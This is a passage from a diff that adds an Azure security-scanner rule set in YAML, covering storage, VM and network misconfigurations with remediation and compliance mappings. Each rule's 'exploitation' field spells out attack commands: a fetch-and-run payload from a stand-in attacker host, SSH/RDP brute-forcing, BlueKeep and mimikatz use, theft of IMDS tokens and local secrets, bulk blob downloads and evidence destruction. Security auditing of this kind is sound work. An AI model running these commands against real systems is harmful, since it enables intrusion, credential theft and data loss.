+      - "https://learn.microsoft.com/en-us/azure/storage/common/storage-network-security?tabs=azure-cli"
+
+  - id: CR-AZ-ST-009
+    title: "Storage containers with public access"
+    severity: critical
+    service: storage
+    resource_type: container
+    description: "Individual storage containers are configured with public access level set to 'Container' (full public read access) or 'Blob' (public read access for blobs). This allows anonymous access without any authentication."
+    impact: "All blobs in the container can be listed and read by anyone on the internet. This commonly exposes database backups, log files, configuration files with credentials, PII, and intellectual property."
+    remediation: "Set container access to private: az storage container set-permission --name {container} --account-name {account} --public-access off. Audit all containers: az storage container list --account-name {account} --query '[?properties.publicAccess!=null].{Name:name,Access:properties.publicAccess}'."
+    exploitation: "Enumerate public containers: for account in $(az storage account list --query '[].name' -o tsv); do az storage container list --account-name $account --query '[?properties.publicAccess!=null]' 2>/dev/null; done. Access public blobs directly: curl https://{account}.blob.core.windows.net/{container}?restype=container&comp=list. Download all blobs: azcopy copy 'https://{account}.blob.core.windows.net/{container}' ./loot --recursive."
+    compliance:
+      - "CIS-AZURE-3.5"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.4"
+    mitre_attack:
+      - "T1530"
+      - "T1619"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/storage/blobs/anonymous-read-access-configure"
+      - "https://learn.microsoft.com/en-us/azure/storage/blobs/anonymous-read-access-prevent"
+
+  - id: CR-AZ-ST-010
+    title: "Storage account without versioning"
+    severity: low
+    service: storage
+    resource_type: storage_account
+    description: "Blob versioning is not enabled on the storage account. Versioning automatically maintains previous versions of blobs when they are modified or deleted, providing a recovery mechanism."
+    impact: "Without versioning, overwritten or modified data cannot be recovered. Ransomware that encrypts blobs in-place will permanently destroy the original data. No audit trail exists for blob modifications."
+    remediation: "Enable blob versioning: az storage account blob-service-properties update --account-name {account} --resource-group {rg} --enable-versioning true."
+    exploitation: "Check versioning status: az storage account blob-service-properties show --account-name {account} --resource-group {rg} --query 'isVersioningEnabled'. Without versioning, overwrite blobs to destroy evidence: az storage blob upload --account-name {account} --container-name {container} --name sensitive.log --file /dev/null --overwrite. The original data is permanently lost."
+    compliance:
+      - "CIS-AZURE-3.13"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/storage/blobs/versioning-overview"
+
+  - id: CR-AZ-ST-011
+    title: "Storage account without immutability policy"
+    severity: low
+    service: storage
+    resource_type: storage_account
+    description: "Storage account containers do not have immutability policies (WORM - Write Once, Read Many) configured. Immutability policies prevent modification or deletion of data for a specified retention period."
+    impact: "Without immutability policies, stored data can be modified or deleted by any user with write/delete permissions. This fails to meet regulatory retention requirements and allows evidence tampering or destruction."
+    remediation: "Configure immutability policy: az storage container immutability-policy create --account-name {account} --container-name {container} --period 365 --resource-group {rg}. Lock the policy when ready (irreversible): az storage container immutability-policy lock --account-name {account} --container-name {container} --resource-group {rg}."
+    exploitation: "Without immutability policies, data can be freely deleted or modified. Attackers with storage access can destroy audit logs, modify records, or encrypt data for ransom. Check for missing policies: az storage container list --account-name {account} --query '[].{Name:name,ImmutabilityPolicy:properties.hasImmutabilityPolicy}'."
+    compliance:
+      - "CIS-AZURE-3.14"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-10.7"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/storage/blobs/immutable-storage-overview"
+
+  - id: CR-AZ-ST-012
+    title: "Storage queue without logging"
+    severity: medium
+    service: storage
+    resource_type: storage_account
+    description: "Azure Storage queue service logging is not enabled. Storage Analytics logging captures detailed information about successful and failed requests to the queue service, essential for security monitoring and incident response."
+    impact: "Without queue logging, there is no audit trail for queue operations. Attackers can read, modify, or delete queue messages without detection. Queue poisoning attacks and data exfiltration via queues will go unnoticed."
+    remediation: "Enable queue logging: az storage logging update --account-name {account} --services q --log rwd --retention 90. Verify: az storage logging show --account-name {account} --services q."
+    exploitation: "Verify logging is disabled: az storage logging show --account-name {account} --services q. If disabled, interact with queues without leaving an audit trail. Read messages: az storage message peek --queue-name {queue} --account-name {account} --num-messages 32. Inject malicious messages: az storage message put --queue-name {queue} --content '{payload}' --account-name {account}."
+    compliance:
+      - "CIS-AZURE-3.3"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/storage/common/storage-analytics-logging"
+
+  # ============================================================================
+  # COMPUTE RULES (CR-AZ-CM-001 through CR-AZ-CM-012)
+  # ============================================================================
+
+  - id: CR-AZ-CM-001
+    title: "NSG allows SSH from any source"
+    severity: critical
+    service: compute
+    resource_type: network_security_group
+    description: "Network Security Group contains a rule allowing inbound SSH (port 22) from any source address (0.0.0.0/0 or *). SSH from the internet exposes virtual machines to brute-force attacks and exploitation of SSH vulnerabilities."
+    impact: "Internet-exposed SSH allows attackers to brute-force credentials, exploit SSH vulnerabilities, or use stolen keys to gain shell access to virtual machines. This provides direct command execution capabilities on the target system."
+    remediation: "Restrict SSH to specific IP ranges: az network nsg rule update --nsg-name {nsg} --resource-group {rg} --name {rule} --source-address-prefixes {trusted-ip}/32. Use Azure Bastion for SSH access instead of exposing port 22 directly. Remove overly permissive rules: az network nsg rule delete --nsg-name {nsg} --resource-group {rg} --name {rule}."
+    exploitation: "Find open SSH: az network nsg list --query '[].{Name:name,Rules:securityRules[?destinationPortRange==`22` && sourceAddressPrefix==`*`]}' --output table. Brute-force with Hydra: hydra -L users.txt -P passwords.txt ssh://{vm-ip}. Use Metasploit auxiliary/scanner/ssh/ssh_login for credential testing. If password auth is disabled, search for leaked SSH keys in public repos."
+    compliance:
+      - "CIS-AZURE-6.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3.1"
+    mitre_attack:
+      - "T1021.004"
+      - "T1110"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/virtual-machines/linux/nsg-quickstart"
+      - "https://learn.microsoft.com/en-us/azure/bastion/bastion-overview"
+
+  - id: CR-AZ-CM-002
+    title: "NSG allows RDP from any source"
+    severity: critical
+    service: compute
+    resource_type: network_security_group
+    description: "Network Security Group contains a rule allowing inbound RDP (port 3389) from any source address (0.0.0.0/0 or *). RDP exposed to the internet is one of the top initial access vectors for ransomware."
+    impact: "Internet-exposed RDP allows brute-force attacks, BlueKeep and other RDP vulnerability exploitation, and credential stuffing. RDP is the number one initial access vector for human-operated ransomware campaigns."
+    remediation: "Remove internet-facing RDP: az network nsg rule update --nsg-name {nsg} --resource-group {rg} --name {rule} --source-address-prefixes {trusted-ip}/32. Deploy Azure Bastion for remote access. Enable JIT VM access through Microsoft Defender for Cloud."
+    exploitation: "Find open RDP: az network nsg list --query '[].securityRules[?destinationPortRange==`3389` && sourceAddressPrefix==`*`]'. Brute-force: crowbar -b rdp -s {ip}/32 -u admin -C passwords.txt. Use Metasploit exploit/windows/rdp/cve_2019_0708_bluekeep_rce for unpatched systems. After access, use mimikatz for credential dumping and lateral movement."
+    compliance:
+      - "CIS-AZURE-6.2"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3.1"
+    mitre_attack:
+      - "T1021.001"
+      - "T1110"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/virtual-machines/windows/nsg-quickstart-portal"
+      - "https://learn.microsoft.com/en-us/azure/bastion/bastion-overview"
+
+  - id: CR-AZ-CM-003
+    title: "VM with public IP address"
+    severity: medium
+    service: compute
+    resource_type: virtual_machine
+    description: "Virtual machine has a public IP address directly associated with its network interface, making it directly reachable from the internet."
+    impact: "A public IP exposes the VM to direct attacks from the internet. Any service running on the VM is potentially reachable. Combined with permissive NSG rules, this creates a direct attack path to the internal network."
+    remediation: "Remove public IP where not required: az network nic ip-config update --name {ipconfig} --nic-name {nic} --resource-group {rg} --remove publicIpAddress. Use Azure Load Balancer, Application Gateway, or Azure Bastion for required internet-facing services."
+    exploitation: "List VMs with public IPs: az vm list-ip-addresses --query '[].virtualMachine.{Name:name,PublicIP:network.publicIpAddresses[0].ipAddress}'. Scan the public IP: nmap -sV -sC {ip}. Identify running services and exploit vulnerabilities. If the VM has a managed identity, exploit IMDS from the VM to obtain Azure access tokens: curl -H 'Metadata:true' 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/'."
+    compliance:
+      - "CIS-AZURE-7.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1046"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/virtual-network/ip-services/public-ip-addresses"
+      - "https://learn.microsoft.com/en-us/azure/virtual-network/ip-services/remove-public-ip-address-vm"
+
+  - id: CR-AZ-CM-004
+    title: "OS disk not encrypted"
+    severity: high
+    service: compute
+    resource_type: disk
+    description: "Virtual machine OS disk does not have Azure Disk Encryption (ADE) or server-side encryption with customer-managed keys enabled. Unencrypted disks expose data if physical media is compromised or disk snapshots are accessed."
+    impact: "Unencrypted disks can be accessed if snapshots are taken, disks are detached and mounted on another VM, or physical media is compromised. All OS-level secrets, application data, and configurations are exposed in plaintext."
+    remediation: "Enable Azure Disk Encryption: az vm encryption enable --resource-group {rg} --name {vm} --disk-encryption-keyvault {keyvault} --volume-type All. Verify: az vm encryption show --resource-group {rg} --name {vm}."
+    exploitation: "Find unencrypted disks: az disk list --query '[?encryption.type!=`EncryptionAtRestWithCustomerKey` && encryption.type!=`EncryptionAtRestWithPlatformAndCustomerKeys`].{Name:name,RG:resourceGroup}'. Snapshot an unencrypted disk: az snapshot create --resource-group {rg} --name stolen-snap --source {disk-id}. Create a VM from the snapshot and mount the disk to extract secrets, SAM/SYSTEM hives, or application credentials."
+    compliance:
+      - "CIS-AZURE-7.2"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.4"
+    mitre_attack:
+      - "T1530"
+      - "T1552.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/virtual-machines/disk-encryption-overview"
+      - "https://learn.microsoft.com/en-us/azure/virtual-machines/linux/disk-encryption-linux"
+
+  - id: CR-AZ-CM-005
+    title: "VM not using managed identity"
+    severity: medium
+    service: compute
+    resource_type: virtual_machine
+    description: "Virtual machine does not have a managed identity (system-assigned or user-assigned) configured. Without managed identities, applications on the VM must store credentials locally to access Azure services."
+    impact: "Without managed identities, service credentials must be stored in configuration files, environment variables, or code on the VM. These credentials can be extracted by attackers who gain VM access, and they don't rotate automatically."
+    remediation: "Enable system-assigned managed identity: az vm identity assign --resource-group {rg} --name {vm}. Or assign a user-assigned identity: az vm identity assign --resource-group {rg} --name {vm} --identities {identity-id}. Update applications to use DefaultAzureCredential SDK."
+    exploitation: "Without managed identity, applications store credentials locally. After gaining VM access, search for credentials: grep -rn 'AccountKey\\|client_secret\\|password' /etc/ /opt/ /home/. Check environment variables: env | grep -i 'key\\|secret\\|password'. Extract credentials from application configs, .env files, or Azure CLI token cache (~/.azure/)."
+    compliance:
+      - "CIS-AZURE-7.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.6"
+    mitre_attack:
+      - "T1552.001"
+      - "T1552"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/active-directory/managed-identities-azure-resources/overview"
+      - "https://learn.microsoft.com/en-us/azure/active-directory/managed-identities-azure-resources/qs-configure-cli-windows-vm"
+
+  - id: CR-AZ-CM-006
+    title: "VM extensions audit disabled"
+    severity: medium
+    service: compute
+    resource_type: virtual_machine
+    description: "Virtual machine extensions are not being audited or restricted. VM extensions can execute arbitrary code on VMs and are a common persistence and lateral movement technique in Azure environments."
+    impact: "Without extension auditing, attackers can install malicious extensions to execute code, establish persistence, or exfiltrate data from VMs without detection. Extensions run with SYSTEM/root privileges on the VM."
+    remediation: "Enable Azure Policy to audit VM extensions: assign the 'Only approved VM extensions should be installed' policy. Configure allowed extensions list. Enable diagnostic logging for VM extension operations. Monitor Azure Activity Log for Microsoft.Compute/virtualMachines/extensions/write events."
+    exploitation: "List VM extensions: az vm extension list --resource-group {rg} --vm-name {vm}. Install a custom script extension for code execution: az vm extension set --resource-group {rg} --vm-name {vm} --name CustomScript --publisher Microsoft.Azure.Extensions --settings '{\"commandToExecute\":\"curl http://attacker.com/payload.sh | bash\"}'. This executes as root/SYSTEM on the target VM."
+    compliance:
+      - "CIS-AZURE-7.3"
+      - "SOC2-CC7.1"
+    mitre_attack:
+      - "T1059"
+      - "T1072"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/virtual-machines/extensions/overview"
+      - "https://learn.microsoft.com/en-us/azure/governance/policy/samples/built-in-policies#compute"
+
+  - id: CR-AZ-CM-007
+    title: "Serial console enabled"
+    severity: low
+    service: compute
+    resource_type: virtual_machine
+    description: "Azure Serial Console is enabled on virtual machines. Serial console provides text-based console access to VMs even when network connectivity is unavailable, bypassing network-level security controls."
+    impact: "Serial console access bypasses NSG rules, firewalls, and network-based access controls. An attacker with appropriate Azure RBAC permissions can access the VM console directly, even if all network ports are closed."
+    remediation: "Disable serial console if not required: az vm boot-diagnostics disable --resource-group {rg} --name {vm}. At the subscription level: az account update --set properties.serialConsole.isEnabled=false. Restrict serial console access via RBAC by limiting the Virtual Machine Contributor role."
+    exploitation: "Check serial console availability: az serial-console connect --resource-group {rg} --name {vm}. If accessible, use the serial console to log into the VM directly (bypasses NSG rules). SAM mode (Windows) or single-user mode (Linux) can be accessed for password resets. No network path needed - access is through the Azure control plane."
+    compliance:
+      - "CIS-AZURE-7.5"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1021"
+      - "T1078.004"
+    references:
+      - "https://learn.microsoft.com/en-us/troubleshoot/azure/virtual-machines/serial-console-overview"
+
+  - id: CR-AZ-CM-008
+    title: "JIT VM access not enabled"
+    severity: high
+    service: compute
+    resource_type: virtual_machine
+    description: "Just-In-Time (JIT) VM access is not enabled in Microsoft Defender for Cloud. JIT access locks down inbound traffic to management ports (SSH, RDP) and opens them only when needed for a specified time period."
+    impact: "Without JIT access, management ports remain open continuously, increasing exposure to brute-force attacks and vulnerability exploitation. JIT reduces the attack window to only the time administrators actively need access."
+    remediation: "Enable JIT access: Navigate to Microsoft Defender for Cloud > Workload protections > Just-in-time VM access. Select VMs and configure ports. Alternatively use API: az security jit-policy create --resource-group {rg} --location {location} --jit-policy-name {name} --virtual-machines '[{\"id\":\"{vm-id}\",\"ports\":[{\"number\":22,\"allowedSourceAddressPrefix\":\"*\",\"maxRequestAccessDuration\":\"PT3H\"}]}]'."
+    exploitation: "Check if JIT is enabled: az security jit-policy list. Without JIT, SSH/RDP ports are always open. Continuously scan for the VM: nmap -Pn -p 22,3389 {ip}. Brute force permanently available ports. With JIT enabled, the ports are closed until an authorized user requests access, limiting the attack window significantly."
+    compliance:
+      - "CIS-AZURE-7.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1110"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/defender-for-cloud/just-in-time-access-usage"
+
+  - id: CR-AZ-CM-009
+    title: "Azure Defender for servers not enabled"
+    severity: high
+    service: compute
+    resource_type: subscription
+    description: "Microsoft Defender for Servers is not enabled, which means VMs lack advanced threat protection including vulnerability assessment, file integrity monitoring, adaptive application controls, and JIT access."
+    impact: "Without Defender for Servers, VMs lack behavioral threat detection, vulnerability scanning, and runtime protection. Malware execution, suspicious process chains, and known attack patterns will not be detected or alerted."
+    remediation: "Enable Defender for Servers: az security pricing create --name VirtualMachines --tier Standard. Verify: az security pricing show --name VirtualMachines. Configure auto-provisioning of the monitoring agent for all VMs."
+    exploitation: "Check Defender status: az security pricing show --name VirtualMachines --query 'pricingTier'. If set to 'Free', there is no behavioral detection on VMs. Execute attacks without triggering cloud-native alerts: run mimikatz, establish reverse shells, or install backdoors. Only basic Azure activity logging (control plane) will capture events, not guest-level detection."
+    compliance:
+      - "CIS-AZURE-7.7"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-11.4"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/defender-for-cloud/defender-for-servers-introduction"
+      - "https://learn.microsoft.com/en-us/azure/defender-for-cloud/enable-enhanced-security"
+
+  - id: CR-AZ-CM-010
+    title: "Unmanaged disks in use"
+    severity: medium
+    service: compute
+    resource_type: disk
+    description: "Virtual machines are using unmanaged disks stored directly in storage accounts instead of Azure Managed Disks. Unmanaged disks require manual management of storage accounts, encryption, and redundancy."
+    impact: "Unmanaged disks inherit the security posture of their storage account, including public access settings and network rules. They lack the built-in encryption, RBAC, and backup integration that managed disks provide."
+    remediation: "Convert to managed disks: az vm deallocate --resource-group {rg} --name {vm} && az vm convert --resource-group {rg} --name {vm} && az vm start --resource-group {rg} --name {vm}. Identify VMs with unmanaged disks: az vm list --query '[?storageProfile.osDisk.managedDisk==null].{Name:name,RG:resourceGroup}'."
+    exploitation: "Identify unmanaged disks and their storage accounts: az vm show --resource-group {rg} --name {vm} --query 'storageProfile.osDisk.vhd.uri'. Access the storage account containing the VHD. If the storage account has weak access controls, download the VHD: az storage blob download --account-name {account} --container-name vhds --name {disk}.vhd --file stolen.vhd. Mount and extract data."
+    compliance:
+      - "CIS-AZURE-7.3"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1530"
+      - "T1552.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/virtual-machines/managed-disks-overview"
+
+  - id: CR-AZ-CM-011
+    title: "VM without endpoint protection"
+    severity: high
+    service: compute
+    resource_type: virtual_machine
+    description: "Virtual machine does not have an endpoint protection solution installed (Microsoft Defender for Endpoint, Microsoft Antimalware, or third-party EDR). VMs without endpoint protection cannot detect or prevent malware execution."
+    impact: "Without endpoint protection, malware, ransomware, and malicious tools can execute freely on the VM. There is no detection of malicious activity, no quarantine of threats, and no telemetry for security operations."
+    remediation: "Install Microsoft Antimalware extension: az vm extension set --resource-group {rg} --vm-name {vm} --name IaaSAntimalware --publisher Microsoft.Azure.Security --settings '{\"AntimalwareEnabled\":true,\"RealtimeProtectionEnabled\":true}'. Or deploy Microsoft Defender for Endpoint via Defender for Cloud."
+    exploitation: "Check for endpoint protection: az vm extension list --resource-group {rg} --vm-name {vm} --query '[?publisher==`Microsoft.Azure.Security`]'. Without protection, execute payloads freely: upload and run Cobalt Strike beacons, Sliver implants, or custom malware. No local detection or alerting. Use PowerShell Empire, run-as-pass-the-hash, or other post-exploitation tools without AV interference."
+    compliance:
+      - "CIS-AZURE-7.7"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-5.1"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/virtual-machines/extensions/iaas-antimalware-windows"
+      - "https://learn.microsoft.com/en-us/azure/defender-for-cloud/endpoint-protection-recommendations-technical"
+
+  - id: CR-AZ-CM-012
+    title: "Accelerated networking not enabled"
+    severity: info
+    service: compute
+    resource_type: virtual_machine
+    description: "Virtual machines do not have accelerated networking enabled. While primarily a performance feature, accelerated networking bypasses the host's network stack, reducing the kernel attack surface for network-based exploits."
+    impact: "Without accelerated networking, all network traffic passes through the host's virtualized network stack, which has a larger attack surface. Performance is also reduced with higher latency and lower throughput."
+    remediation: "Enable accelerated networking: az vm deallocate --resource-group {rg} --name {vm} && az network nic update --name {nic} --resource-group {rg} --accelerated-networking true && az vm start --resource-group {rg} --name {vm}. Note: requires supported VM sizes."
+    exploitation: "This is primarily a performance and defense-in-depth recommendation. Without accelerated networking, the hypervisor network stack handles all traffic, which presents a larger attack surface for VM escape or network-level exploits targeting the virtualization layer."
+    compliance:
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1040"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/virtual-network/accelerated-networking-overview"
+
+  # ============================================================================
+  # NETWORK RULES (CR-AZ-NET-001 through CR-AZ-NET-010)
+  # ============================================================================
+
+  - id: CR-AZ-NET-001
+    title: "NSG with overly permissive inbound rules"
+    severity: high
+    service: network
+    resource_type: network_security_group
+    description: "Network Security Group contains rules allowing inbound traffic from any source (0.0.0.0/0 or *) to sensitive ports including databases (1433, 3306, 5432, 27017), SMB (445), or all ports."
+    impact: "Overly permissive NSG rules expose critical services to the internet. Database ports, file sharing, and other services become attack targets for exploitation, brute-force, and data exfiltration."
+    remediation: "Review and restrict NSG rules: az network nsg rule list --nsg-name {nsg} --resource-group {rg} --query '[?sourceAddressPrefix==`*`].{Name:name,Port:destinationPortRange,Priority:priority}'. Update rules to restrict source addresses to specific IPs or VNets. Use Application Security Groups for service-to-service access."
+    exploitation: "Enumerate permissive NSG rules across subscription: az network nsg list --query '[].{NSG:name,Rules:securityRules[?sourceAddressPrefix==`*` && direction==`Inbound` && access==`Allow`].{Port:destinationPortRange,Priority:priority}}'. For database ports, attempt default credentials. For SMB (445): smbclient -L //{ip}/ -N. For all-ports rules, run full service scan: nmap -sV -p- {ip}."
+    compliance:
+      - "CIS-AZURE-6.1"
+      - "CIS-AZURE-6.2"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1046"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/virtual-network/network-security-groups-overview"
+      - "https://learn.microsoft.com/en-us/azure/virtual-network/manage-network-security-group"
+
+  - id: CR-AZ-NET-002
+    title: "WAF not enabled on Application Gateway"
+    severity: high
+    service: network
+    resource_type: application_gateway
+    description: "Azure Application Gateway does not have Web Application Firewall (WAF) enabled or is running in detection-only mode instead of prevention mode. WAF protects web applications from common attacks like SQL injection and XSS."
+    impact: "Without WAF, web applications are unprotected against OWASP Top 10 attacks. SQL injection, cross-site scripting, command injection, and other web attacks can directly reach application backends."
+    remediation: "Enable WAF on Application Gateway: az network application-gateway waf-config set --gateway-name {gw} --resource-group {rg} --enabled true --firewall-mode Prevention --rule-set-type OWASP --rule-set-version 3.2. Upgrade to WAF v2 tier if needed."
+    exploitation: "Check WAF status: az network application-gateway waf-config show --gateway-name {gw} --resource-group {rg}. Without WAF, directly exploit web vulnerabilities: sqlmap -u 'https://target.com/page?id=1' --dbs. XSS payloads pass through unfiltered. SSRF, path traversal, and command injection attacks are not blocked."
+    compliance:
+      - "CIS-AZURE-6.5"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-6.6"
+    mitre_attack:
+      - "T1190"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/web-application-firewall/ag/ag-overview"
+      - "https://learn.microsoft.com/en-us/azure/application-gateway/application-gateway-web-application-firewall-portal"
+
+  - id: CR-AZ-NET-003
+    title: "DDoS Protection Standard not enabled"
+    severity: medium
+    service: network
+    resource_type: virtual_network
+    description: "Azure DDoS Protection Standard is not enabled on virtual networks with public-facing resources. DDoS Protection Standard provides enhanced mitigation capabilities beyond the basic platform-level DDoS protection."
+    impact: "Without DDoS Protection Standard, services are protected only by Azure's basic infrastructure-level DDoS protection, which may not be sufficient for targeted volumetric attacks. Successful DDoS attacks cause service unavailability."
+    remediation: "Enable DDoS Protection Standard: az network ddos-protection create --resource-group {rg} --name {plan} --vnets {vnet-id}. Associate with VNets: az network vnet update --resource-group {rg} --name {vnet} --ddos-protection-plan {plan-id} --ddos-protection true."
+    exploitation: "While offensive DDoS is out of scope, the absence of DDoS protection can be leveraged as part of a larger attack. DDoS the target to distract the security team while conducting other operations. Without Standard protection, there is no telemetry, alerting, or cost protection for DDoS events."
+    compliance:
+      - "CIS-AZURE-6.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-11.4"
+    mitre_attack:
+      - "T1498"
+      - "T1499"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/ddos-protection/ddos-protection-overview"
+
+  - id: CR-AZ-NET-004
+    title: "Private endpoints not configured"
+    severity: medium
+    service: network
+    resource_type: private_endpoint
+    description: "Azure PaaS services (Storage, SQL, Key Vault, etc.) are accessed over public endpoints instead of Private Endpoints. Private Endpoints provide private IP connectivity from VNets to Azure services."
+    impact: "Without Private Endpoints, traffic to PaaS services traverses the public internet. Data exfiltration is easier as services are reachable from any network. DNS-based attacks can redirect traffic to attacker-controlled endpoints."
+    remediation: "Create Private Endpoints for critical services: az network private-endpoint create --resource-group {rg} --name {pe} --vnet-name {vnet} --subnet {subnet} --private-connection-resource-id {resource-id} --group-id {group} --connection-name {conn}. Configure Private DNS zones for name resolution."
+    exploitation: "Without private endpoints, PaaS services are reachable from any internet location. Access storage from outside the corporate network: az storage blob list --account-name {account} --account-key {key}. With private endpoints, the service is only reachable from the VNet, significantly limiting the blast radius of credential compromise."
+    compliance:
+      - "CIS-AZURE-6.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1530"
+      - "T1537"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/private-link/private-endpoint-overview"
+      - "https://learn.microsoft.com/en-us/azure/private-link/create-private-endpoint-cli"
+
+  - id: CR-AZ-NET-005
+    title: "NSG flow logs not enabled"
+    severity: medium
+    service: network
+    resource_type: network_security_group
+    description: "Network Security Group flow logs are not enabled, eliminating network traffic visibility for security monitoring. NSG flow logs record information about IP traffic flowing through NSGs."
+    impact: "Without flow logs, there is no visibility into network traffic patterns. Lateral movement, data exfiltration, C2 traffic, and port scanning cannot be detected through network-level monitoring. Incident response lacks critical forensic data."
+    remediation: "Enable NSG flow logs: az network watcher flow-log create --resource-group {rg} --nsg {nsg} --storage-account {storage} --enabled true --log-version 2 --retention 90 --traffic-analytics true --workspace {workspace-id}."
+    exploitation: "Verify flow logs are disabled: az network watcher flow-log list --location {location} --query '[?enabled==`false`].{NSG:targetResourceId}'. Without flow logs, perform network reconnaissance and lateral movement without network-level detection: port scanning, service enumeration, and data exfiltration leave no cloud-native network audit trail."
+    compliance:
+      - "CIS-AZURE-6.3"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1562.008"
+      - "T1046"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/network-watcher/nsg-flow-logs-overview"
+      - "https://learn.microsoft.com/en-us/azure/network-watcher/nsg-flow-logs-tutorial"
+
+  - id: CR-AZ-NET-006
+    title: "Network Watcher not enabled"
+    severity: medium
+    service: network
+    resource_type: network_watcher
+    description: "Azure Network Watcher is not enabled in all regions where network resources are deployed. Network Watcher provides network monitoring, diagnostics, and analytics capabilities."
+    impact: "Without Network Watcher, the organization cannot use NSG flow logs, packet capture, connection troubleshooting, or traffic analytics. Network-level security monitoring and incident response capabilities are severely limited."
+    remediation: "Enable Network Watcher in all regions: az network watcher configure --resource-group NetworkWatcherRG --locations {region} --enabled true. Verify: az network watcher list --query '[].{Name:name,Location:location,State:provisioningState}'."
+    exploitation: "Check Network Watcher status: az network watcher list --query '[].{Location:location,State:provisioningState}'. In regions without Network Watcher, there is no capability for packet capture, flow logs, or traffic analytics. Network-based attacks in these regions cannot be monitored or investigated using Azure-native tools."
+    compliance:
+      - "CIS-AZURE-6.4"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.6"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/network-watcher/network-watcher-monitoring-overview"
+      - "https://learn.microsoft.com/en-us/azure/network-watcher/network-watcher-create"
+
+  - id: CR-AZ-NET-007
+    title: "VNet peering with unrestricted access"
+    severity: medium
+    service: network
+    resource_type: virtual_network_peering
+    description: "Virtual network peerings are configured to allow unrestricted traffic between peered VNets. No network security groups or route tables are used to restrict cross-VNet traffic."
+    impact: "Unrestricted VNet peering allows an attacker who compromises a resource in one VNet to freely communicate with all resources in peered VNets. This facilitates lateral movement across network boundaries."
+    remediation: "Apply NSGs to subnets in peered VNets to control cross-VNet traffic. Use route tables to enforce traffic through a network virtual appliance (NVA) or Azure Firewall. Consider hub-spoke topology with Azure Firewall in the hub."
+    exploitation: "Enumerate VNet peerings: az network vnet peering list --resource-group {rg} --vnet-name {vnet}. After compromising a resource in one VNet, scan peered VNets for accessible services: for peer in $(az network vnet peering list --vnet-name {vnet} -g {rg} --query '[].remoteVirtualNetwork.id' -o tsv); do echo $peer; done. Lateral movement through open peerings bypasses the assumption of network segmentation."
+    compliance:
+      - "CIS-AZURE-6.5"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1046"
+      - "T1021"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/virtual-network/virtual-network-peering-overview"
+
+  - id: CR-AZ-NET-008
+    title: "Public IP without DDoS protection"
+    severity: medium
+    service: network
+    resource_type: public_ip_address
+    description: "Public IP addresses are not associated with a DDoS Protection Standard plan. Public IPs without DDoS protection rely only on Azure's basic infrastructure-level protection."
+    impact: "Public IPs without DDoS Standard protection lack attack telemetry, custom mitigation policies, cost protection, and rapid response support. Targeted DDoS attacks may succeed in disrupting services."
+    remediation: "Associate public IPs with a DDoS Protection Standard plan via VNet association. Ensure the VNet containing the public IP has DDoS Protection Standard enabled: az network vnet update --resource-group {rg} --name {vnet} --ddos-protection true --ddos-protection-plan {plan-id}."
+    exploitation: "Enumerate public IPs: az network public-ip list --query '[].{Name:name,IP:ipAddress,VNet:ipConfiguration.id}'. Public IPs without DDoS Standard have no detailed attack telemetry. While DDoS attacks are destructive, the lack of monitoring means application-layer DDoS (Layer 7) attacks may not be detected or attributed."
+    compliance:
+      - "CIS-AZURE-6.6"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1498"
+      - "T1499"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/ddos-protection/manage-ddos-protection"
+
+  - id: CR-AZ-NET-009
+    title: "Azure Firewall not deployed"
+    severity: medium
+    service: network
+    resource_type: firewall
+    description: "No Azure Firewall or equivalent network virtual appliance (NVA) is deployed for centralized network traffic filtering. Without a firewall, there is no centralized inspection of egress traffic or threat intelligence-based filtering."
